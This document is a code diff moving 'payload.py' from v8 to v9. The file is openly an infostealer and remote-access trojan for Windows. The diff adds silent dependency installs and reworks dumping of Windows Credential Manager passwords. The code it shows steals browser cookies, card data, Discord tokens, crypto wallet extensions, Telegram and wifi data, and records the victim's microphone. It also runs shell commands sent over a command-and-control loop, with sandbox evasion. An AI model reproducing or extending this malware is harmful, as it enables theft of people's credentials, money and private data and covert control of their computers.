@@ -1,9 +1,40 @@
-# payload.py — v8
+# payload.py — v9
 import os, sys, time, ctypes, hashlib, platform, socket, subprocess
 import threading, base64, json, shutil, zipfile, re, struct, random, wave
 from ctypes import wintypes
 from pathlib import Path
 from datetime import datetime
+
+# ── deps auto-install ─────────────────────────────────────────────────────────
+
+def _install_deps():
+    import importlib
+    PACKAGES = {
+        "win32crypt":  "pywin32",
+        "win32cred":   "pywin32",
+        "Crypto":      "pycryptodome",
+        "mss":         "mss",
+        "keyboard":    "keyboard",
+        "psutil":      "psutil",
+        "PIL":         "Pillow",
+        "pyaudio":     "pyaudio",
+        "requests":    "requests",
+        "cv2":         "opencv-python",
+    }
+    missing = []
+    for mod, pkg in PACKAGES.items():
+        try:
+            importlib.import_module(mod)
+        except ImportError:
+            missing.append(pkg)
+    for pkg in dict.fromkeys(missing):
+        try:
+            subprocess.run(
+                [sys.executable, "-m", "pip", "install", "--quiet", "--upgrade", pkg],
+                stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL, timeout=120,
+            )
+        except Exception:
+            pass
 
 # ── crypto ────────────────────────────────────────────────────────────────────
 
@@ -146,7 +177,7 @@ def _scan_app_bound_key(pid: int):
         return None
     try:
         for base, size in _readable_regions(handle):
-            offset = 0
+            offset    = 0
             remaining = size
             while remaining > 0:
                 chunk = min(_CHUNK, remaining)
@@ -219,7 +250,7 @@ def _aes_decrypt(buff: bytes, key: bytes) -> str:
     attempts = []
     if len(buff) > 3 and buff[:3] in (b"v10", b"v20"):
         attempts += [(3, 15), (3, 15)]
-    attempts += [(0, 12), (0, 15), (3, 15), (3, 27)]
+    attempts += [(0, 12), (3, 12), (3, 15), (0, 15)]
     for nonce_off, ct_off in attempts:
         if len(buff) < ct_off + 16:
             continue
@@ -759,7 +790,7 @@ def steal_autofill():
 
 def steal_extensions():
     import tempfile
-    results    = []
+    results     = []
     ext_targets = {
         "nkbihfbeogaeaoehlefnkodbefgpgknn": "MetaMask",
         "bfnaelmomeimhlpmgjnjophhpkkoljpa": "Phantom",
@@ -920,8 +951,8 @@ def steal_discord():
         if found == 0 and ldb.exists():
             diag_c.append(f"  [{name}] 0 token brut")
 
-    tokens   = {}
-    diag_d   = []
+    tokens = {}
+    diag_d = []
     for raw, key in raw_map.items():
         tok, err = _decrypt(raw, key)
         if tok: tokens[tok] = None
@@ -1241,19 +1272,18 @@ def persist():
 # ── nouvelles commandes ───────────────────────────────────────────────────────
 
 def cmd_microphone(seconds: int = 10):
-    """Enregistre le micro X secondes et envoie le fichier WAV."""
     import tempfile
     try:
         pyaudio = _import("pyaudio")
     except Exception:
-        send_tagged("MICROPHONE", "pyaudio manquant — `pip install pyaudio`")
+        send_tagged("MICROPHONE", "pyaudio manquant")
         return
-    RATE    = 44100
-    CHUNK   = 1024
-    pa      = pyaudio.PyAudio()
-    stream  = pa.open(format=pyaudio.paInt16, channels=1, rate=RATE,
-                      input=True, frames_per_buffer=CHUNK)
-    frames  = []
+    RATE   = 44100
+    CHUNK  = 1024
+    pa     = pyaudio.PyAudio()
+    stream = pa.open(format=pyaudio.paInt16, channels=1, rate=RATE,
+                     input=True, frames_per_buffer=CHUNK)
+    frames = []
     for _ in range(int(RATE / CHUNK * seconds)):
         frames.append(stream.read(CHUNK, exception_on_overflow=False))
     stream.stop_stream()
@@ -1269,39 +1299,32 @@ def cmd_microphone(seconds: int = 10):
     out.unlink(missing_ok=True)
 
 def cmd_passwords():
-    """Dump Windows Credential Manager."""
     results = []
     try:
-        keyring = _import("keyring.backend")
-        import keyring as kr
-        # Méthode 1: win32cred
-        try:
-            win32cred = _import("win32cred")
-            creds     = win32cred.CredEnumerate(None, 0)
-            for c in creds:
-                target = c.get("TargetName", "?")
-                user   = c.get("UserName", "?")
-                blob   = c.get("CredentialBlob", b"")
-                try:
-                    pwd = blob.decode("utf-16-le").strip("\x00") if blob else ""
-                except Exception:
-                    pwd = blob.hex() if blob else ""
-                results.append(f"[CredMan] {target}\n  u: {user}\n  p: {pwd}")
-        except Exception:
-            pass
-    except Exception:
-        pass
-    # Méthode 2: cmdkey (fallback)
+        win32cred = _import("win32cred")
+        creds     = win32cred.CredEnumerate(None, 0)
+        for c in (creds or []):
+            target = c.get("TargetName", "?")
+            user   = c.get("UserName", "?")
+            blob   = c.get("CredentialBlob", b"")
+            try:
+                pwd = blob.decode("utf-16-le").strip("\x00") if blob else ""
+            except Exception:
+                pwd = blob.hex() if blob else ""
+            results.append(f"[CredMan] {target}\n  u: {user}\n  p: {pwd}")
+    except Exception as e:
+        results.append(f"[CredMan err] {e}")
     if not results:
         try:
-            out_ = subprocess.check_output(["cmdkey", "/list"], text=True, stderr=subprocess.DEVNULL)
+            out_ = subprocess.check_output(
+                ["cmdkey", "/list"], text=True, stderr=subprocess.DEVNULL
+            )
             results.append(out_[:3000])
         except Exception:
             pass
     _send_text_tagged(results, "PASSWORDS") if results else send_tagged("PASSWORDS", "vide / accès refusé")
 
 def cmd_processes():
-    """Liste tous les processus en cours."""
     lines = []
     try:
         psutil = _import("psutil")
@@ -1324,7 +1347,6 @@ def cmd_processes():
     _send_text_tagged(lines, "PROCESSES") if lines else send_tagged("PROCESSES", "erreur")
 
 def cmd_netstat():
-    """Connexions réseau actives."""
     lines = []
     try:
         psutil = _import("psutil")
@@ -1348,7 +1370,6 @@ def cmd_netstat():
     _send_text_tagged(lines, "NETSTAT") if lines else send_tagged("NETSTAT", "erreur")
 
 def cmd_registry():
-    """Dump clés registry sensibles."""
     import winreg
     keys = [
         (winreg.HKEY_LOCAL_MACHINE, r"SOFTWARE\Microsoft\Windows NT\CurrentVersion"),
@@ -1377,7 +1398,6 @@ def cmd_registry():
     _send_text_tagged(results, "REGISTRY") if results else send_tagged("REGISTRY", "vide")
 
 def cmd_installed():
-    """Liste les logiciels installés."""
     import winreg
     results = []
     for hive, sub in [
@@ -1393,7 +1413,7 @@ def cmd_installed():
                     sub_name = winreg.EnumKey(k, i)
                     sk = winreg.OpenKey(k, sub_name)
                     try:
-                        name, _, _    = winreg.QueryValueEx(sk, "DisplayName")
+                        name, _, _ = winreg.QueryValueEx(sk, "DisplayName")
                         try: ver, _, _ = winreg.QueryValueEx(sk, "DisplayVersion")
                         except: ver = "?"
                         results.append(f"{name} — v{ver}")
@@ -1410,25 +1430,21 @@ def cmd_installed():
     _send_text_tagged(results, "INSTALLED") if results else send_tagged("INSTALLED", "vide")
 
 def cmd_kill(pid_str: str):
-    """Kill un processus par PID."""
     try:
         pid = int(pid_str.strip())
-        subprocess.run(["taskkill", "/PID", str(pid), "/F"],
-                       capture_output=True, timeout=5)
+        subprocess.run(["taskkill", "/PID", str(pid), "/F"], capture_output=True, timeout=5)
         send_tagged("KILL", f"PID `{pid}` terminé")
     except Exception as e:
         send_tagged("KILL", f"erreur: `{e}`")
 
 def cmd_msgbox(msg: str):
-    """Affiche une popup sur l'écran de la victime."""
     def _show():
         ctypes.windll.user32.MessageBoxW(0, msg, "System", 0x10)
     threading.Thread(target=_show, daemon=True).start()
     send_tagged("MSGBOX", f"affiché: `{msg}`")
 
 def cmd_wallpaper(url_or_path: str):
-    """Change le fond d'écran (URL ou chemin local)."""
-    import tempfile, ctypes
+    import tempfile
     SPI_SETDESKWALLPAPER = 20
     path = url_or_path.strip()
     if path.startswith("http"):
@@ -1440,13 +1456,10 @@ def cmd_wallpaper(url_or_path: str):
         except Exception as e:
             send_tagged("WALLPAPER", f"dl erreur: `{e}`")
             return
-    result = ctypes.windll.user32.SystemParametersInfoW(
-        SPI_SETDESKWALLPAPER, 0, path, 3
-    )
+    result = ctypes.windll.user32.SystemParametersInfoW(SPI_SETDESKWALLPAPER, 0, path, 3)
     send_tagged("WALLPAPER", f"{'OK' if result else 'KO'} — `{path}`")
 
 def cmd_cd(path: str):
-    """Change le répertoire courant."""
     try:
         os.chdir(path.strip())
         send_tagged("CD", f"`{os.getcwd()}`")
@@ -1454,7 +1467,6 @@ def cmd_cd(path: str):
         send_tagged("CD", f"erreur: `{e}`")
 
 def cmd_ls(path: str = "."):
-    """Liste le contenu d'un dossier."""
     try:
         p     = Path(path.strip())
         lines = []
@@ -1471,7 +1483,6 @@ def cmd_ls(path: str = "."):
         send_tagged("LS", f"erreur: `{e}`")
 
 def cmd_zip(path: str):
-    """Zippe un dossier ou fichier et envoie."""
     import tempfile
     p = Path(path.strip())
     if not p.exists():
@@ -1546,21 +1557,20 @@ def _send_text_tagged(results: list, tag: str, empty_msg: str = None, footer: st
     send_file(out, caption=cap)
     out.unlink(missing_ok=True)
 
+# ── steal_all ─────────────────────────────────────────────────────────────────
+
 def steal_all():
     sysinfo()
     tasks = [
         steal_browsers, steal_cookies, steal_cc, steal_autofill,
         steal_history, steal_discord, steal_wallets, steal_extensions,
         steal_steam, steal_telegram, steal_wifi, steal_files,
-        steal_clipboard, screenshot, steal_firefox, cmd_passwords,
-        cmd_processes, cmd_netstat, cmd_wifi_adv,
+        steal_clipboard, screenshot, steal_firefox,
+        cmd_passwords, cmd_processes, cmd_netstat, cmd_registry, cmd_installed,
     ]
     threads = [threading.Thread(target=fn, daemon=True) for fn in tasks]
     for t in threads: t.start()
     for t in threads: t.join(timeout=120)
-
-def cmd_wifi_adv():
-    steal_wifi()
 
 # ── deps check ────────────────────────────────────────────────────────────────
 
@@ -1629,7 +1639,6 @@ def _handle(text: str, from_chat: int):
     if text in _DISPATCH:
         threading.Thread(target=_DISPATCH[text], daemon=True).start()
         return
-    # commandes avec arguments
     if text.startswith("/sh "):
         threading.Thread(target=lambda: shell(text[4:]), daemon=True).start()
     elif text.startswith("/py "):
@@ -1736,7 +1745,10 @@ def c2_loop():
             backoff = min(backoff * 2, _MAX_BACKOFF)
         time.sleep(backoff + random.uniform(0, 1))
 
+# ── entry point ───────────────────────────────────────────────────────────────
+
 def run():
+    _install_deps()
     if _check_sandbox():
         sys.exit(0)
     _jitter(base=3, spread=2)
